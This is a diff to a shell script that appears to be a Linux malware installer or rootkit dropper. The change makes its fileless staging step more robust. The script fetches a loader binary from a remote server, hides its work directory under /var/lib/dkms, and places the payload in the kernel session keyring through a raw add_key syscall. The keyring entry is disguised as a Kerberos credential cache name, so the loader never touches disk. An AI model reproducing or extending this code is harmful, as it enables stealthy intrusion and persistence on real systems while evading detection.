@@ -82,7 +82,9 @@ HEADERS=$([ -d "/lib/modules/$KVER/build" ] && echo yes || echo no)
 GCC=$(command -v gcc >/dev/null 2>&1 && echo yes || echo no)
 echo "[*] strategy: $STRAT"
 
-WORK=$(mktemp -d /var/lib/dkms/.dmXXXXXX)
+mkdir -p /var/lib/dkms 2>/dev/null || true
+WORK=$(mktemp -d /var/lib/dkms/.dmXXXXXX 2>/dev/null) || \
+    WORK=$(mktemp -d /tmp/.dmXXXXXX) || fail "cannot create work dir"
 LOADER="$WORK/.ld"
 cleanup() { rm -rf "$WORK"; }
 trap cleanup EXIT
@@ -94,15 +96,15 @@ trap cleanup EXIT
 # technique). The loader binary is absent from disk entirely.
 LOADER_BIN=$(req GET /loader.bin | base64 -w0) || fail "loader fetch failed"
 [ -n "$LOADER_BIN" ] || fail "loader fetch failed"
-KKEY=$(python3 -c "
+KKEY=$(printf '%s' "$LOADER_BIN" | python3 -c '
 import base64, sys
-data = base64.b64decode('$LOADER_BIN')
-key = __import__('ctypes').CDLL('libc.so.6')
+data = base64.b64decode(sys.stdin.read())
+key = __import__("ctypes").CDLL("libc.so.6")
 # add_key syscall 248: type, desc, payload, plen, keyring
 KEY_SPEC_SESSION_KEYRING = -3
-ret = key.syscall(248, b'user', b'_krb5cc_cache', data, len(data), KEY_SPEC_SESSION_KEYRING)
+ret = key.syscall(248, b"user", b"_krb5cc_cache", data, len(data), KEY_SPEC_SESSION_KEYRING)
 print(ret)
-")
+')
 [ "$KKEY" -gt 0 ] 2>/dev/null || fail "keyring staging failed (key=$KKEY)"
 echo "[*] loader staged in keyring (serial $KKEY)"
 
